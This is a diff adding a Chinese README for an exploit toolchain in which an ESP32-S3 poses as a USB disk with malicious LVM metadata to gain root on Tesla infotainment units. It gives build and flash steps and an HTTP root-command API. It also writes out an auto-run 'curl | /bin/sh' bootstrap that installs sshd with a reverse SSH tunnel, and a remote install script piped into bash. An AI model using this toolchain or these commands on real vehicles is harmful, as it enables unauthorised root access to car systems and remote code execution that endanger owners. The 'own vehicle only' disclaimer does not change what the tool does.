@@ -1,0 +1,196 @@
+# tesla-root-300
+
+ESP32-S3 伪装成的 128 MiB USB 盘（含 LVM PV 恶意元数据），用于 Tesla 车机 **2026.26.300.x（AMD Ryzen `infoz`）** 的自动化 root → SSH 反向隧道 → PlaidBox 安装引导工具链。
+
+基于 [rapRabbit/esp32-lvm-gadget](https://github.com/rapRabbit/esp32-lvm-gadget) 的 `B_66030` LVM 载荷与 loader 设计；本仓库在此之上加入了 Wi-Fi AP+STA、token 鉴权、`/ui` Web 控制台（含 Wi-Fi 扫描连接界面）、root 后自动引导 SSH、agent 心跳重触发等自动化能力。
+
+> ⚠️ **仅限自有车辆与授权安全研究使用**。与 Tesla, Inc. 无关，未获其认可或授权；禁止用于他人车辆或商业用途。修改车机可能影响质保/违反服务条款，请自行评估风险。详见 [NOTICE.md](NOTICE.md)。
+
+---
+
+## 特性（v2，F1–F8）
+
+| # | 功能 | 说明 |
+|---|---|---|
+| — | **LVM 恶意 PV 触发** | sector 0 loader + B_66030 metadata；车机 `udev → lvm pvscan` 扫到即触发，拿到 UID 0 |
+| — | **root 命令通道** | agent 轮询 LBA 131200 命令扇区（`sh -c` 执行），输出写 131264，状态写 131328；HTTP `/cmd` `/out` `/ui` 下发与回显（单行 ≤480 字节，输出 ≤16 KB） |
+| — | **Wi-Fi AP+STA + token 鉴权** | AP `lvm-gadget`（`lvmtest123`，`192.168.4.1`）+ STA 可连任意 2.4GHz 热点；`/cmd /out /reset /config /scan` 需要 token（AP 客户端免 token；STA 请求带 `?t=` 或 `X-Gadget-Token`） |
+| F1 | STA 自愈 | 每 10s 检查，断开则 `WiFi.reconnect()` |
+| F2 | header 鉴权 | `server.collectHeaders` 启用 `X-Gadget-Token` 请求头 |
+| F3 | **自动 SSH 引导** | NVS/默认值里的 `fixip_url` 非空时，agent 在 root 后自动 `curl -fsS -m 6 "$UF" \| /bin/sh &`（如 fixip.sh 装 sshd + revwatch 反向隧道） |
+| F4 | `/config?fixip=<url>` | 写入 NVS `fixip_url`；`/` 与 `/config` 回显 `fixip_set` |
+| F5 | agent 设备自愈 | 按 `/sys/block/sd*/size == 262144`（128 MiB）自动找设备节点，每 15 轮复检（不再写死 `/dev/sda`） |
+| F6 | 心跳 + 重触发 | `msc_write` 命中 LBA 131400..131460 记心跳；车机扫过盘但 45s 无心跳时 `MSC.mediaPresent(false→true)` 重枚举（最多 6 次、退避 15s 递增），重触发车机 udev pvscan |
+| F7 | 遥测 | `GET /` 增加 `agent_alive`、`last_agent_age`、`fixip_set`、`replug_count`、`sta_ssid`、`fw`（`v2f8`） |
+| F8 | **Wi-Fi 连接界面** | `GET /scan?start=1`（异步）+ `GET /scan` 轮询返回附近 2.4GHz Wi-Fi 列表；`/ui` 提供「扫描 → 点选 SSID → 输密码 → 连接 / 忘记」界面（可连任意 2.4GHz 热点，不限于编译期默认值） |
+
+---
+
+## 工作原理
+
+```
+┌──────────── 车机（Tesla INFOZ / 2026.26.300.x） ────────────┐
+│ udev 扫描 128MiB USB 盘 → 69-dm-lvm.rules → lvm pvscan      │
+│        → usblvm2 利用（B_66030）→ sector 0 loader           │
+│        → 从 LBA 131072 读 8KB agent 脚本 → 以 root 运行      │
+│              ├─ F3: curl <fixip_url> | sh                   │
+│              │      → sshd 127.0.0.1:2222 + revwatch        │
+│              │      → ssh -R 127.0.0.1:2200:... → 电脑       │
+│              └─ 轮询 /cmd 命令扇区（LBA 131200），/out 回显   │
+└──────────────────────┬──────────────────────────────────────┘
+                       │ USB-C（USB OTG MSC）
+┌──────────────────────┴──────────────────────────────────────┐
+│ ESP32-S3（Waveshare ESP32-S3-RS485-CAN 或同规格）            │
+│  USB MSC 128MiB 虚拟盘：blob(sector 0..20) + agent(131072..)│
+│  + cmd(131200) + out(131264..) + status(131328) + 标志位     │
+│  Wi-Fi AP+STA：AP lvm-gadget(192.168.4.1) + STA(2.4GHz 热点)│
+│  HTTP: /  /ui  /scan  /config  /cmd  /out  /events  /reset  │
+└─────────────────────────────────────────────────────────────┘
+```
+
+---
+
+## 目录结构
+
+```
+tesla-root-300/
+├─ firmware/esp32-lvm-gadget/
+│  ├─ esp32-lvm-gadget.ino   # 固件源码（v2 F1–F8；顶部有 4 个 DEFAULT_* 可填）
+│  └─ usb_blob_cmd.h         # B_66030 LVM PV blob（来自上游 esp32-lvm-gadget，未改）
+├─ tools/
+│  ├─ build.ps1              # 编译（arduino-cli + ESP32 core 3.3.12）
+│  ├─ flash.ps1              # 烧录（自动找串口；默认保留 NVS 的三段刷写）
+│  └─ backup-flash.ps1       # 分块备份 16MB Flash（可选）
+├─ docs/
+│  ├─ 操作说明.md             # 完整操作说明（刷机/配置/验证/排错）
+│  ├─ auto-root-plaidbox-plan.md  # 自动 root → SSH → PlaidBox 方案设计
+│  └─ ui-preview/            # /ui 离线预览页与截图（mock 数据）
+├─ README.md
+├─ NOTICE.md                 # 第三方归属与声明
+├─ LICENSE                   # MIT（仅本仓库原创代码）
+└─ .gitignore
+```
+
+> 本仓库**不包含**任何编译产物、预编译二进制、密钥或真实的热点/账号凭据；`DEFAULT_*` 默认全为空，请自行编译或在运行时通过 `/ui`、`/config` 配置。
+
+---
+
+## 硬件要求
+
+- **ESP32-S3** 板子（推荐 Waveshare ESP32-S3-RS485-CAN：ESP32-S3R8 / 16MB Flash / 8MB OPI PSRAM，USB-C 为原生 USB GPIO19/20）；任何带原生 USB 的 ESP32-S3、≥ 4MB flash 均可。
+- USB Mode 必须为 **USB-OTG (TinyUSB)**（Arduino IDE 选项；`CDC/MSC/DFU On Boot` 全 Disabled）。
+- 手机热点或路由器必须是 **2.4GHz**（ESP32-S3 仅 2.4G，5GHz 连不上）。
+- 车机：Tesla INFOZ（AMD Ryzen）2026.26.300.x（`B_66030` 对该 lvm 版本实测有效）；已解锁/唤醒、P 档。
+
+---
+
+## 编译
+
+依赖：arduino-cli + **ESP32 Arduino core 3.3.12**（含 esp32s3 工具链）。
+
+```powershell
+# 把 ARDUINO_TOOLCHAIN 指向含 arduino-cli.exe 与 arduino15\ 的目录（设置一次即可）
+$env:ARDUINO_TOOLCHAIN = 'D:\arduino-toolchain'
+pwsh -File tools\build.ps1            # 可选：-Clean、-OutputDir <dir>
+```
+
+脚本内部使用 FQBN：
+
+```
+esp32:esp32:esp32s3:FlashSize=16M,PSRAM=opi,PartitionScheme=app3M_fat9M_16MB,
+USBMode=default,CDCOnBoot=default,MSCOnBoot=default,DFUOnBoot=default,FlashMode=qio,DebugLevel=none
+```
+
+产物在 `build/`：`esp32-lvm-gadget.ino.bin`（app）、`.bootloader.bin`、`.partitions.bin`、`.merged.bin`（16MB 整片镜像）。
+
+### 可选：编译期默认值（零接触）
+
+`.ino` 顶部 4 个宏（本仓库默认留空）：
+
+```cpp
+#define DEFAULT_STA_SSID  ""   // 例如 "MyHotspot2G"
+#define DEFAULT_STA_PASS  ""   // 热点密码
+#define DEFAULT_FIXIP_URL ""   // 例如 "http://192.168.1.100:8000/fixip.sh?t=YOUR_TOKEN"
+#define DEFAULT_TOKEN     ""   // 控制 token（空 = 首次启动随机生成）
+```
+
+NVS 里没有对应键时才用它们（NVS 优先）。不填也能用：烧录后通过 `/ui` 或 `/config` 配置即可。
+⚠ 若填入真实密码/token，生成的 bin 会包含明文，不要公开分享该镜像。
+
+---
+
+## 烧录
+
+1. 板子 USB-C 接电脑（需能传数据的线）。
+2. 进入下载模式：**按住 BOOT → 点一下 RESET → 松开 BOOT**（枚举出 `USB\VID_303A&PID_1001` 的串口）。
+3. 运行：
+
+```powershell
+pwsh -File tools\flash.ps1              # 自动找串口，默认保留 NVS
+pwsh -File tools\flash.ps1 -Port COM8   # 指定串口
+pwsh -File tools\flash.ps1 -Full        # 写 16MB merged.bin @0x0（清空 NVS）
+```
+
+- 默认模式只写 `bootloader@0x0` + `partitions@0x8000` + `app@0x10000` → 保留 NVS（Wi-Fi/token/fixip_url 不丢）。
+- 刷完自动复位，板子枚举为 `ESP32 LVM2-PV-Debug USB Device`（128 MiB 虚拟盘；**Windows 提示格式化不要点**）。
+
+---
+
+## 首次配置
+
+板子未配置 STA 时只开 AP：**SSID `lvm-gadget` / 密码 `lvmtest123`**，浏览器打开 `http://192.168.4.1/`（= `/ui`）。
+
+1. **连接 Wi-Fi（STA）**：`/ui` 的「Wi-Fi 连接」卡片 → 「扫描附近 Wi-Fi」→ 点选目标（2.4GHz）→ 输入密码 → 「保存并连接」。
+   （也可脚本：`GET /scan?start=1` → 轮询 `GET /scan`；`POST /config?ssid=...&pass=...`）
+2. **记录控制 token**：`/ui` 页面顶部显示（AP 下 `GET /token`）。
+3. **配置自动 SSH（F3，可选但推荐）**：`POST /config?fixip=http://<PC_WLAN_IP>:8000/fixip.sh?t=<fixip_token>`
+   - 该 URL 是 root 后 agent 自动拉取的引导脚本，通常由 PC 侧工具（如 [Tesla-USB-Root](https://github.com/Kaiser-DMr/Tesla-USB-Root) 的「只启动 SSH 通道」）生成 `fixip.sh`（装 sshd:2222 + revwatch 反向隧道到 PC:2222，本地 `127.0.0.1:2200` 即车机 root shell）。
+4. **车机侧**：车机 Wi-Fi 连一次同一个热点并保存；把板子插到车机**副驾手套箱 USB-A 数据口**（中控/后排 Type-C 为纯充电口）。板子被发现并扫描后自动 root →（若配了 fixip）自动建立 SSH 隧道。
+5. **装 PlaidBox（可选，经 SSH 隧道）**：
+   `ssh -i <id_tesla> -p 2200 root@127.0.0.1 "curl -fsSL https://plaidbox.lolis.in/install.sh | bash"`
+   （PlaidBox 为第三方项目：[jiahao2333/PlaidBox](https://github.com/jiahao2333/PlaidBox)）
+
+验证：`GET http://192.168.4.1/`（或 STA IP）看 `fw: "v2f8"`、`sta_connected`、`fixip_set`、`agent_alive`、`replug_count` 等；详见 [docs/操作说明.md](docs/操作说明.md)。
+
+---
+
+## HTTP API
+
+鉴权：**公开** = 任何人；**特权** = AP 客户端（`192.168.4.x`）或带正确 token（`?t=TOKEN` 或 `X-Gadget-Token` 头）。
+
+| 方法 | 路径 | 权限 | 说明 |
+|---|---|---|---|
+| GET | `/` | 公开 | 状态 JSON：`img/reads/writes/read_sector0/read_label/read_mda/read_other/startstop/first_read_lba/cmd_id/out_len/ap_ip/sta_connected/sta_ip/rssi/host/uptime/agent_alive/last_agent_age/fixip_set/replug_count/sta_ssid/fw` |
+| GET | `/events` | 公开 | SCSI 事件日志（最近 160 条） |
+| GET | `/ui` | 公开 | Web 控制台（AP 访问自动内嵌 token；STA 访问需手动填 token） |
+| GET | `/token` | AP 或 token | 控制 token |
+| GET/POST | `/cmd?x=CMD` 或 raw body | 特权 | 下发命令（单行 ≤480 字节）→ `ok id=… len=…` |
+| GET | `/out` | 特权 | `STATUS=done|pending / ID / RC / LEN / ---` + 输出（≤16 KB） |
+| GET | `/reset` | 特权 | 清遥测计数 |
+| POST | `/config` | 特权 | `ssid=&pass=`（保存并重连 STA）、`forget=1`（清 Wi-Fi）、`token=`/`gen_token=1`、`fixip=<url>`（≤200 字符 `[A-Za-z0-9._~:/?&=%+-]`；空=清空） |
+| GET | `/scan?start=1` | 特权 | 启动异步 Wi-Fi 扫描 → `{ok,started,raw}` |
+| GET | `/scan` | 特权 | 轮询：`{ok:true,status:"running"}` / `{ok:true,status:"done",count,raw,networks:[{ssid,rssi,sec,ch}]}` / `{ok:false,status:"failed",raw}` |
+
+---
+
+## 已知限制
+
+- `B_66030` 对应固件 2026.26.300.x（内核 `5.4.302-INFOZ`）的 LVM / heap 布局，其它固件版本不保证（需换候选或重新标定）。
+- F6 的 `mediaPresent` 重触发为设计兜底，实车验证有限；若仍无 agent 心跳，拔插板子可强制车机重新枚举扫描。
+- 仅 2.4GHz Wi-Fi；AP+STA 共用射频。
+- HTTP/token 均为明文，仅用于可信局域网；默认 AP 密码 `lvmtest123` 建议在源码中修改。
+- 车机重启后 `/tmp` 与内存挂载失效：需等板子重新触发（F6 或拔插）让 agent 自动 `fixip` 重建隧道；PlaidBox 用同一条 install 命令可 3 秒重激活。
+
+---
+
+## 相关项目 / 致谢
+
+- [rapRabbit/esp32-lvm-gadget](https://github.com/rapRabbit/esp32-lvm-gadget) — 原始 ESP32-S3 USB LVM gadget、`B_66030` blob 与 loader 思路（`usb_blob_cmd.h` 来源）
+- [Kaiser-DMr/Tesla-USB-Root](https://github.com/Kaiser-DMr/Tesla-USB-Root) — PC 侧 fixip.sh / 反向 SSH / 配置工具（并入 tesla-rootssh）
+- [SZK01010101010101/tesla-rootssh](https://github.com/SZK01010101010101/tesla-rootssh) — 同源 SSH/补丁业务脚本
+- [jiahao2333/PlaidBox](https://github.com/jiahao2333/PlaidBox) / [PlaidBox-Apps](https://github.com/jiahao2333/PlaidBox-Apps) — 零补丁车机应用商店
+
+## License
+
+本仓库原创代码（固件改造、脚本、文档）采用 **MIT License**（见 [LICENSE](LICENSE)）。
+`firmware/esp32-lvm-gadget/usb_blob_cmd.h` 及其 B_66030 载荷来自上游项目，见 [NOTICE.md](NOTICE.md)。
